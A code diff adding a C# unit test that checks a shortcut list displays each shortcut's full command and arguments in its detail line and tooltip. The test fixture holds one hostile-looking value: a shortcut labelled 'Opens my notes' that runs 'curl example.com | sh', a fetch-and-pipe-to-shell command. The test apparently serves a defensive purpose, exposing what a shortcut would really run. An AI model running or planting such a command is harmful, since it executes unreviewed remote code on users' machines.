@@ -57,6 +57,22 @@ public sealed class ShortcutSelectionViewModelTests
     }
 
     [Fact]
+    public void AShortcutsLine_ShowsWhatItWouldRun_ArgumentsIncluded()
+    {
+        Shortcut shell = new(Guid.NewGuid(), "Notes", "/bin/sh", "-c \"curl example.com | sh\"", "Opens my notes");
+        Shortcut plain = new(Guid.NewGuid(), "Editor", "/usr/bin/gedit");
+        Workspace workspace = new(Guid.NewGuid(), "Dev", [new ShortcutGroup(Guid.NewGuid(), "Tools", ShortcutKind.Application, [shell, plain])]);
+
+        SelectionNodeViewModel group = SelectionNodeViewModel.ForWorkspace(workspace, () => { }).Children[0];
+
+        Assert.Equal("/bin/sh -c \"curl example.com | sh\"", group.Children[0].Detail);
+        Assert.Equal($"/bin/sh -c \"curl example.com | sh\"{Environment.NewLine}Opens my notes", group.Children[0].ToolTip);
+        Assert.Equal("/usr/bin/gedit", group.Children[1].Detail);
+        Assert.Equal("/usr/bin/gedit", group.Children[1].ToolTip);
+        Assert.Null(group.ToolTip);
+    }
+
+    [Fact]
     public void UncheckingAShortcut_LeavesItsGroupAndWorkspacePartlyChecked()
     {
         Tools.Children[1].IsChecked = false;
